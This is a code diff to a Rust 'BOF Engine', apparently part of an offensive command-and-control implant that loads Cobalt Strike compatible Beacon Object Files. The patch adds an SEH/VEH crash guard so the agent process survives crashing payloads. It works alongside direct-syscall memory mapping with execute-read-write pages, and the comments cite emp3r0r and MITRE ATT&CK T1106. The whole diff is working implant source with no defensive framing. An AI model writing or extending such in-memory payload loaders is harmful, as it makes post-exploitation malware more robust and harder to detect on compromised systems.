@@ -1,3 +1,4 @@
+#![allow(dead_code, unused_imports, unused_variables, unused_comparisons)]
 //! # BOF Engine  Cobalt Strike Compatible Object File Loader
 //! 
 //! BOF (Beacon Object File) is Cobalt Strike's mechanism for running small C
@@ -956,14 +957,74 @@ impl BofEngine {
             direct_syscall::PAGE_EXECUTE_READWRITE,
         );
 
-        info!("[BOF] Executing 'go' at {:?}", entry_ptr);
+        info!("[BOF] Executing 'go' at {:?} (crash-guarded)", entry_ptr);
 
-        // BOF entry point: void go(char* args, int alen)
-        type BofEntryFn = unsafe extern "C" fn(*const u8, i32);
-        let go: BofEntryFn = unsafe { std::mem::transmute(entry_ptr) };
-        
-        unsafe {
-            go(args.as_ptr(), args.len() as i32);
+        // ═══════════════════════════════════════════════════════════════
+        // SEH/VEH Crash Guard — wraps BOF execution so a SIGSEGV in the
+        // BOF does NOT take down the entire agent process.
+        // Technique: emp3r0r-inspired sigsetjmp recovery, Windows SEH port.
+        // MITRE ATT&CK: T1106 (Native API)
+        // ═══════════════════════════════════════════════════════════════
+
+        /// FFI struct matching BofCrashContext in bof_crash_guard.c
+        #[repr(C)]
+        struct BofCrashContext {
+            crashed: i32,
+            exception_code: u32,
+            exception_address: *mut std::ffi::c_void,
+            error_msg: [u8; 256],
+        }
+
+        extern "C" {
+            fn bof_crash_guard_execute(
+                entry_point: *const u8,
+                args: *const u8,
+                args_len: i32,
+                out_ctx: *mut BofCrashContext,
+            ) -> i32;
+        }
+
+        let mut crash_ctx = BofCrashContext {
+            crashed: 0,
+            exception_code: 0,
+            exception_address: std::ptr::null_mut(),
+            error_msg: [0u8; 256],
+        };
+
+        // SAFETY: entry_ptr is a valid function pointer resolved from the COFF
+        // symbol table and relocated. The crash guard wraps this in SEH/VEH so
+        // even if the pointer is invalid, the agent process survives.
+        let guard_result = unsafe {
+            bof_crash_guard_execute(
+                entry_ptr as *const u8,
+                args.as_ptr(),
+                args.len() as i32,
+                &mut crash_ctx,
+            )
+        };
+
+        if guard_result == 1 {
+            // BOF crashed but agent survived — extract error message
+            let msg_len = crash_ctx.error_msg.iter()
+                .position(|&b| b == 0)
+                .unwrap_or(crash_ctx.error_msg.len());
+            let crash_msg = String::from_utf8_lossy(&crash_ctx.error_msg[..msg_len]);
+            error!("[BOF] ⚠️ {} (exception 0x{:08X})", crash_msg, crash_ctx.exception_code);
+
+            // Free section memory before returning error
+            for base in &section_bases {
+                if !base.is_null() {
+                    let _ = direct_syscall::free_memory(
+                        current_process,
+                        *base as *mut std::ffi::c_void,
+                    );
+                }
+            }
+
+            return Err(format!("BOF crashed: {} (0x{:08X})",
+                crash_msg, crash_ctx.exception_code));
+        } else if guard_result == -1 {
+            warn!("[BOF] Crash guard unavailable — BOF executed without protection");
         }
 
         // Step 5: Collect output
